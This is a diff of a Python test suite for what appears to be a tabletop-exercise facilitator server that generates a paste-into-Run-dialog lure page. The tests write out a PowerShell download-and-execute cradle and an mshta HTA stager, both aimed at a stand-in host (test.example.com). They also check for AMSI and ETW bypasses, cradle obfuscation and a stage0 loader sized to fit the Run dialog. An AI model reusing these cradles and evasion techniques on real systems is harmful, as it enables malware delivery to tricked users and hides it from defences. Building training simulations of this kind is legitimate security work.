@@ -457,7 +457,7 @@ class FacilitatorTests(unittest.TestCase):
                     server._difficulty = 'normal'
 
     def test_evasion_modifies_clipboard_cradle(self):
-        """Toggling evasion rewrites the PAYLOAD_COMMAND in the participant index.html."""
+        """Toggling evasion rewrites PAYLOAD_COMMAND to use a stage0 loader."""
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             index_html = (
@@ -486,32 +486,37 @@ class FacilitatorTests(unittest.TestCase):
                         data = json.load(response)
                     self.assertTrue(data['ok'])
                     self.assertIn('launch', data)
+                    self.assertTrue(data['launch']['within_budget'])
                     html = (root / 'index.html').read_text()
-                    # Standard evasion uses -c with inline command
-                    self.assertIn('-c "', html)
-                    self.assertNotIn('iwr ', html)
-                    self.assertIn('msiInit', html)
-                    self.assertIn('Net.WebClient', html)
-                    self.assertIn('test.example.com', html)
-                    # Switch to full — adds ETW patch + cradle obfuscation
+                    # Cradle now points to stage0.ps1 loader (not inline evasion)
+                    self.assertIn('stage0.ps1', html)
+                    self.assertNotIn('msiInit', html)
+                    # stage0.ps1 contains the actual evasion
+                    stage0 = (root / 'stage0.ps1').read_text()
+                    self.assertIn('msiInit', stage0)
+                    self.assertIn('Tls12', stage0)
+                    self.assertIn('test.example.com/ttx/stage1.ps1', stage0)
+                    # Switch to full — stage0 gains ETW + cradle obfuscation
                     body = json.dumps({'level': 'full'}).encode()
                     req = Request(base + '/api/evasion', data=body,
                                   headers={'Content-Type': 'application/json'})
                     with urlopen(req) as response:
                         json.load(response)
                     html = (root / 'index.html').read_text()
-                    self.assertIn('-c "', html)
-                    self.assertIn('PSEtwLogProvider', html)
-                    self.assertIn('scriptblock', html)
-                    # Revert to off — restores original iwr format
+                    self.assertIn('stage0.ps1', html)
+                    stage0 = (root / 'stage0.ps1').read_text()
+                    self.assertIn('PSEtwLogProvider', stage0)
+                    self.assertIn('scriptblock', stage0)
+                    # Revert to off — stage0 removed, direct stage1 cradle
                     body = json.dumps({'level': 'off'}).encode()
                     req = Request(base + '/api/evasion', data=body,
                                   headers={'Content-Type': 'application/json'})
                     with urlopen(req) as response:
                         json.load(response)
                     html = (root / 'index.html').read_text()
-                    self.assertIn('iwr ', html)
-                    self.assertNotIn('msiInit', html)
+                    self.assertIn('stage1.ps1', html)
+                    self.assertNotIn('stage0', html)
+                    self.assertFalse((root / 'stage0.ps1').exists())
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
@@ -560,7 +565,7 @@ class FacilitatorTests(unittest.TestCase):
                     server._evasion_flags = saved
 
     def test_evasion_cradle_obfuscation(self):
-        """Cradle flag breaks IEX and Net.WebClient patterns in the clipboard command."""
+        """Cradle flag puts obfuscated download in stage0.ps1, not the clipboard."""
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             index_html = (
@@ -588,13 +593,17 @@ class FacilitatorTests(unittest.TestCase):
                     with urlopen(req) as response:
                         data = json.load(response)
                     self.assertTrue(data['ok'])
+                    self.assertTrue(data['launch']['within_budget'])
+                    # Clipboard points to stage0 loader (no obfuscation inline)
                     html = (root / 'index.html').read_text()
-                    # Cradle uses -c with inline obfuscated command
-                    self.assertIn('-c "', html)
-                    self.assertNotIn('IEX(', html)
-                    self.assertIn('test.example.com', html)
-                    self.assertIn('scriptblock', html)
-                    self.assertIn("'Net.Web','Client'", html)
+                    self.assertIn('stage0.ps1', html)
+                    self.assertNotIn('scriptblock', html)
+                    # stage0.ps1 contains the obfuscated download
+                    stage0 = (root / 'stage0.ps1').read_text()
+                    self.assertIn('scriptblock', stage0)
+                    self.assertIn("'Net.Web','Client'", stage0)
+                    self.assertIn('test.example.com/ttx/stage1.ps1', stage0)
+                    self.assertNotIn('IEX(', stage0)
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
@@ -731,10 +740,13 @@ class FacilitatorTests(unittest.TestCase):
                     html = (root / 'index.html').read_text()
                     self.assertIn('mshta http://test.example.com/ttx/stage1.hta', html)
                     self.assertNotIn('powershell -w hidden', html)
-                    # stage1.hta is served with a VBScript wrapper
+                    # stage1.hta is served with a VBScript wrapper using -enc
                     hta = (root / 'stage1.hta').read_text()
                     self.assertIn('WScript.Shell', hta)
-                    self.assertIn('http://test.example.com/ttx/stage1.ps1', hta)
+                    self.assertIn('-enc ', hta)
+                    enc_match = hta.split('-enc ')[1].split('"')[0]
+                    decoded = base64.b64decode(enc_match).decode('utf-16-le')
+                    self.assertIn('http://test.example.com/ttx/stage1.ps1', decoded)
                     # Revert — HTA removed, powershell cradle restored
                     body = json.dumps({'flags': {'lolbin': False}}).encode()
                     req = Request(base + '/api/weaponization', data=body,
@@ -873,13 +885,19 @@ class FacilitatorTests(unittest.TestCase):
                     self.assertLess(result.index('Restore-Ntdll'), result.index('GZipStream'))
                     self.assertNotIn('# Comment', result)
                     self.assertNotIn('Invoke-WebRequest', result)
-                    # LOLBin cradle active with obfuscated contents inside the HTA
+                    # LOLBin cradle active; HTA downloads stage0 (evasion is on)
                     html = (root / 'index.html').read_text()
                     self.assertIn('mshta http://test.example.com/ttx/stage1.hta', html)
                     hta = (root / 'stage1.hta').read_text()
-                    self.assertIn('http://test.example.com/ttx/stage1.ps1', hta)
-                    self.assertIn('scriptblock', hta)
-                    self.assertIn('msiInit', hta)
+                    self.assertIn('-enc ', hta)
+                    enc_match = hta.split('-enc ')[1].split('"')[0]
+                    decoded = base64.b64decode(enc_match).decode('utf-16-le')
+                    self.assertIn('stage0.ps1', decoded)
+                    # stage0 carries the evasion; HTA just downloads it
+                    stage0 = (root / 'stage0.ps1').read_text()
+                    self.assertIn('msiInit', stage0)
+                    self.assertIn('scriptblock', stage0)
+                    self.assertIn('http://test.example.com/ttx/stage1.ps1', stage0)
                     # Revert everything — originals restored byte-for-byte
                     for route, payload in [
                         ('/api/evasion', {'level': 'off'}),
@@ -943,22 +961,21 @@ class FacilitatorTests(unittest.TestCase):
                             data = json.load(response)
                         self.assertTrue(data['ok'])
 
-                    # Cradle should use -c with inline command (not -enc)
+                    # Cradle should use stage0 loader and fit in Run dialog
                     html = (root / 'index.html').read_text()
                     m = re.search(r'let PAYLOAD_COMMAND = `([^`]+)`;', html)
                     self.assertIsNotNone(m, "PAYLOAD_COMMAND not found in index.html")
                     payload_cmd = m.group(1)
                     launch = server._launch_diagnostics(payload_cmd)
-                    self.assertFalse(launch['within_budget'])
-                    self.assertGreater(launch['command_length'], launch['command_limit'])
-                    self.assertIn('-c "', payload_cmd)
+                    self.assertTrue(launch['within_budget'])
+                    self.assertIn('stage0.ps1', payload_cmd)
                     self.assertNotIn('mshta', payload_cmd)
-                    self.assertNotIn('-enc ', payload_cmd)
-                    # Verify cradle contents inline
-                    self.assertIn('msiInit', payload_cmd)
-                    self.assertIn('Tls12', payload_cmd)
-                    self.assertIn('scriptblock', payload_cmd)
-                    self.assertIn('http://test.example.com/ttx/stage1.ps1', payload_cmd)
+                    # Evasion is in stage0.ps1, not the clipboard
+                    stage0 = (root / 'stage0.ps1').read_text()
+                    self.assertIn('msiInit', stage0)
+                    self.assertIn('Tls12', stage0)
+                    self.assertIn('scriptblock', stage0)
+                    self.assertIn('http://test.example.com/ttx/stage1.ps1', stage0)
 
                     # Script body is compressed (extra-hard), verify via decompression
                     result = (script_dir / 'install.ps1').read_text()
@@ -980,6 +997,56 @@ class FacilitatorTests(unittest.TestCase):
                     server._evasion_flags = saved_ev
                     server._weapon_flags = saved_wp
                     server._difficulty = 'normal'
+
+    def test_cradle_always_fits_run_dialog(self):
+        """Every evasion/weapon combination produces a cradle within the Run dialog budget."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            index_html = (
+                '<script>\n'
+                'let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://test.example.com/ttx/stage1.ps1 -useb | iex"`;\n'
+                '</script>\n'
+            )
+            (root / 'index.html').write_text(index_html)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            (script_dir / 'install.ps1').write_text('$Tool = "alpha"\n')
+            saved_ev = dict(server._evasion_flags)
+            saved_wp = dict(server._weapon_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                server._weapon_flags = {'unhook': False, 'mitigation': False, 'lolbin': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base_url = f'http://127.0.0.1:{httpd.server_port}'
+                    combos = [
+                        {'amsi': True},
+                        {'etw': True},
+                        {'cradle': True},
+                        {'strings': True},
+                        {'amsi': True, 'etw': True, 'cradle': True, 'strings': True},
+                    ]
+                    for flags in combos:
+                        full = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False, **flags}
+                        body = json.dumps({'flags': full}).encode()
+                        req = Request(base_url + '/api/evasion', data=body,
+                                      headers={'Content-Type': 'application/json'})
+                        with urlopen(req) as response:
+                            data = json.load(response)
+                        self.assertTrue(data['ok'])
+                        self.assertTrue(
+                            data['launch']['within_budget'],
+                            f"Evasion {flags} exceeds Run dialog limit: "
+                            f"{data['launch']['command_length']}/{data['launch']['command_limit']}",
+                        )
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved_ev
+                    server._weapon_flags = saved_wp
 
     def test_cors_preflight(self):
         """OPTIONS requests return CORS headers for the in-page console."""
